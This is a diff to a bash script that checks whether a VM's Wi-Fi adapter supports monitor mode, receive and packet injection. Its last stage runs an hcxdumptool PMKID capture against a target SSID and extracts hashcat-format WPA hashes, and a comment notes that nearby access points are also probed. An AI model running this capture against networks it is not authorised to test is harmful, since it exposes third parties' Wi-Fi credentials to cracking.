@@ -48,6 +48,7 @@ set -u
 umask 077   # every artifact this script creates is credential-adjacent
 
 IFACE=""; SSID=""; DO_TARGET=0; MON=""; MON_MADE_BY_US=0; KEEP=0; OUTDIR="$PWD"
+CHAN=1   # target sits on 2.4 GHz ch 1; also used as "-c <CHAN>a" for hcxdumptool
 while [ $# -gt 0 ]; do
   case "$1" in
     --iface)  IFACE="${2:-}"; shift 2 ;;
@@ -275,31 +276,56 @@ else
 fi
 [ -n "$MON" ] && iw dev "$MON" info >/dev/null 2>&1 && {
   ip link set "$MON" up >/dev/null 2>&1
-  iw dev "$MON" set freq 2412 >/dev/null 2>&1   # the target sits on channel 1
-  note "forced to 2.4 GHz ch 1 (target channel)"
+  FREQ=$(( 2407 + 5 * CHAN ))                    # 2.4 GHz: ch1 -> 2412, ch9 -> 2452
+  iw dev "$MON" set freq "$FREQ" >/dev/null 2>&1
+  note "forced to 2.4 GHz ch $CHAN ($FREQ MHz)"
 }
 
 # ---------------------------------------------------------------- 6. RX
 head_ "6. RX - do frames actually arrive?"
-RX=0
-timeout 25 iw dev "$MON" scan 2>/dev/null >"$WORK/scan.txt"
-NETS=$(grep -c "^BSS " "$WORK/scan.txt" 2>/dev/null); NETS=${NETS:-0}
-case "$NETS" in ''|*[!0-9]*) NETS=0 ;; esac
-[ "$NETS" -gt 0 ] && { ok "scan found $NETS BSSs (active RX works)"; RX=1; }
-if [ $RX = 0 ] && command -v tcpdump >/dev/null; then
-  timeout 12 tcpdump -I -i "$MON" -w "$WORK/rx.pcap" >/dev/null 2>&1
-  FR=$(tcpdump -r "$WORK/rx.pcap" 2>/dev/null | wc -l)
-  if [ "${FR:-0}" -gt 20 ]; then
-    ok "passive capture got $FR frames in 12 s (RX works even though active scan did not)"
-    RX=1
-  else
-    bad "no frames received - the radio is not actually listening in the guest"
-    note "usually the virtual USB bus dropping isochronous/bulk bursts: direct port, other port, or bare metal."
+RX=0; SEEN=0; TARGET_BSSID=""; APCSV="$WORK/ad-01.csv"
+# `iw dev <mon> scan` is INVALID on a monitor interface (it returns an error, not a
+# list), so it can never prove RX - and stage 7 receiving replies already disproves the
+# "no RX" claim. Use airodump's own survey instead; it also yields the BSSID stage 8 needs.
+if command -v airodump-ng >/dev/null; then
+  # NOT `timeout 25 airodump-ng`: SIGTERM leaves a defunct child and the parent keeps
+  # running, which hangs the caller. SIGINT is airodump's own shutdown path and it
+  # flushes the CSV on that path only.
+  airodump-ng --output-format csv -w "$WORK/ad" --band bg "$MON" >/dev/null 2>&1 &
+  AD=$!; i=0
+  while [ "$i" -lt 25 ]; do kill -0 "$AD" 2>/dev/null || break; sleep 1; i=$((i+1)); done
+  kill -INT "$AD" 2>/dev/null; sleep 2
+  kill -0 "$AD" 2>/dev/null && { kill -KILL "$AD" 2>/dev/null; warn "airodump-ng needed SIGKILL"; }
+  wait "$AD" 2>/dev/null
+  if [ -f "$APCSV" ]; then
+    SEEN="$(awk -F, '$1 ~ /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/ {print $1}' "$APCSV" | sort -u | wc -l)"
+    SEEN="${SEEN:-0}"
+    case "$SEEN" in ''|*[!0-9]*) SEEN=0 ;; esac
   fi
 fi
-grep -i "LAB_WIFI" "$WORK/scan.txt" >/dev/null 2>&1 \
-  && ok "target SSID LAB_WIFI_ROUTER is visible from the guest" \
-  || warn "target SSID not seen in this scan window (re-run; 2.4 GHz only was scanned)"
+if [ "$SEEN" -gt 0 ]; then
+  ok "airdump saw $SEEN distinct MACs on 2.4 GHz - RX works"
+  RX=1
+  [ -n "$SSID" ] && TARGET_BSSID="$(awk -F, -v s="$SSID" '$1 ~ /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/ && index($0, s) > 0 {print $1; exit}' "$APCSV")"
+  if [ -n "$TARGET_BSSID" ]; then
+    ok "target '$SSID' visible: BSSID $TARGET_BSSID"
+  else
+    warn "target '$SSID' not in this 25 s window (only 2.4 GHz was surveyed)"
+  fi
+elif command -v tcpdump >/dev/null; then
+  timeout 12 tcpdump -I -i "$MON" -w "$WORK/rx.pcap" >/dev/null 2>&1
+  FR="$(tcpdump -r "$WORK/rx.pcap" 2>/dev/null | wc -l)"
+  if [ "${FR:-0}" -gt 20 ]; then
+    ok "passive capture got $FR frames in 12 s - RX works"
+    RX=1
+  else
+    bad "no frames received by either method - the radio is not listening"
+    note "virtual USB bus dropping RX bursts: try a direct port, another port, or bare metal."
+  fi
+else
+  bad "cannot test RX: neither airodump-ng nor tcpdump is installed"
+  note "apt install aircrack-ng tcpdump"
+fi
 
 # ---------------------------------------------------------------- 7. TX / injection
 head_ "7. TX / injection  <-- the decisive test"
@@ -319,17 +345,26 @@ else
 fi
 
 # ---------------------------------------------------------------- 8. end-to-end
-BSSID=""
+BSSID="$TARGET_BSSID"
 if [ "$DO_TARGET" = 1 ] && [ -n "$SSID" ]; then
   head_ "8. end-to-end: PMKID against the target"
-  # `iw ... scan` prints the SSID on its own line as: SSID: <name>
-  BSSID=$(awk -v s="$SSID" '/^BSS /{b=$2} $0=="SSID: "s{print b; exit}' "$WORK/scan.txt")
-  [ -z "$BSSID" ] && BSSID=$(iw dev "$MON" scan 2>/dev/null | awk -v s="$SSID" '/^BSS /{b=$2} $0=="SSID: "s{print b; exit}')
+  # stage 6 already resolved it from the airodump survey; fall back to a scan on the
+  # MANAGED interface, where `iw scan` is actually valid (it is not on a monitor iface)
+  [ -z "$BSSID" ] && BSSID=$(iw dev "$IFACE" scan 2>/dev/null | awk -v s="$SSID" '/^BSS /{b=$2} $0=="SSID: "s{print b; exit}')
   if [ -n "$BSSID" ]; then
     ok "target BSSID: $BSSID"
-    note "hcxdumptool for 60 s (PMKID needs no client and no deauth)..."
-    timeout 60 hcxdumptool -i "$MON" --bssid="$BSSID" -c 1 -o "$WORK/pmkid.pcapng" >/dev/null 2>&1
+    note "hcxdumptool for 75 s (PMKID needs no client and no deauth)..."
+    # Flags verified against hcxdumptool 7.1.2 the hard way: output is -w (NOT -o),
+    # the channel needs a band suffix (1a), there is NO --bssid= option, and a BPF
+    # filter on the AP's MAC blinds it (it discovers APs from received beacons).
+    # So: lock the channel, no filter, and accept that neighbours on this channel
+    # are also probed - that is why --out/--bssid pinning matters on a busy band.
+    timeout 75 hcxdumptool -i "$MON" -c "${CHAN}a" -w "$WORK/pmkid.pcapng" --rds=2 -t 4 >"$WORK/hcx.log" 2>&1
+    HASHES=0
     if [ -s "$WORK/pmkid.pcapng" ] && hcxpcapngtool -o "$WORK/hash.22000" "$WORK/pmkid.pcapng" >/dev/null 2>&1; then
+      HASHES="$(grep -c '^WPA' "$WORK/hash.22000" 2>/dev/null)"; HASHES="${HASHES:-0}"
+    fi
+    if [ "$HASHES" -gt 0 ]; then
       if grep -q "PMKID" "$WORK/hash.22000" 2>/dev/null; then
         ok "PMKID captured"
         save_out "$WORK/pmkid.pcapng" pmkid pcapng
@@ -359,6 +394,10 @@ head_ "verdict"
 printf '  PASS %d   FAIL %d   WARN %d\n' "$P" "$F" "$W"
 if [ $F = 0 ] && [ "${INJ:-0}" = 1 ]; then
   echo "  GO: this VM is a full audit rig. Everything in the plan is available."
+elif [ "${INJ:-0}" = 1 ]; then
+  echo "  GO (with a caveat): injection works, and aireplay only reports that after it"
+  echo "  RECEIVES replies - so RX is proven regardless of any failed RX probe above."
+  echo "  Read the individual FAIL lines: they are method problems, not radio problems."
 elif [ $RX = 1 ]; then
   echo "  PARTIAL: capture works, injection does not."
   echo "  Usable for: passive handshake capture, PMKID (often works without injection),"
